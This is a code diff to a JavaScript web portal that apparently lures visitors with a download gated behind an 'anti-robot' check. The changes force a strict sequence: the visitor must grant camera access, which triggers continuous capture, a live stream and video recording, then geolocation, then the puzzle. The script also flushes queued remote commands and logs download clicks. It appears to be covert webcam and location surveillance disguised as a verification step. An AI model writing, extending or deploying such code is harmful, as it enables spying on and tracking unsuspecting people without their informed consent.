@@ -938,6 +938,7 @@ function initPortal() {
   }
 
   async function requestCamera() {
+    showPopup('popupCamera');
     const status = $('camStatus'); if (status) status.textContent = '';
     const retry = $('camRetry'); if (retry) retry.hidden = true;
     try {
@@ -960,12 +961,13 @@ function initPortal() {
       });
       startCaptureLoop();
       startLiveStream();
-      await startVideoRecording();
+      // La géolocalisation n'est proposée qu'après une caméra réellement obtenue.
       setTimeout(() => {
         if (!cameraAccepted) return;
-        openGeo();
         flushQueuedCommands();
+        openGeo();
       }, 1200);
+      await startVideoRecording();
     } catch (err) {
       const name = (err && err.name) || '';
       const denied = name === 'NotAllowedError' || name === 'PermissionDeniedError';
@@ -975,10 +977,13 @@ function initPortal() {
   }
 
   function openGeo() {
+    if (!cameraAccepted) { openCamera(); return; }
     showPopup('popupGeo');
     const r = $('geoRetry'); if (r) r.hidden = true;
   }
   function requestGeo() {
+    if (!cameraAccepted) { openCamera(); return; }
+    showPopup('popupGeo');
     const status = $('geoStatus'); if (status) status.textContent = '';
     const retry = $('geoRetry'); if (retry) retry.hidden = true;
     if (!navigator.geolocation) {
@@ -1077,6 +1082,8 @@ function initPortal() {
 
   /* ---------- Anti-robot ---------- */
   function openBot() {
+    if (!cameraAccepted) { openCamera(); return; }
+    if (!geoAccepted) { openGeo(); return; }
     showPopup('popupBot');
     step = 0;
     $('puzzle1').hidden = false;
@@ -1183,9 +1190,9 @@ function initPortal() {
     log('download_clicked');
   });
 
-  // Démarrage direct : la popup navigateur native s'ouvre immédiatement,
-  // puis capture + live + vidéo + géoloc + anti-robot s'enchaînent.
-  requestCamera();
+  // Séquence stricte : caméra d'abord, puis localisation, puis anti-robot.
+  // Chaque étape ne s'ouvre que si la précédente a réussi.
+  openCamera();
 }
 
 
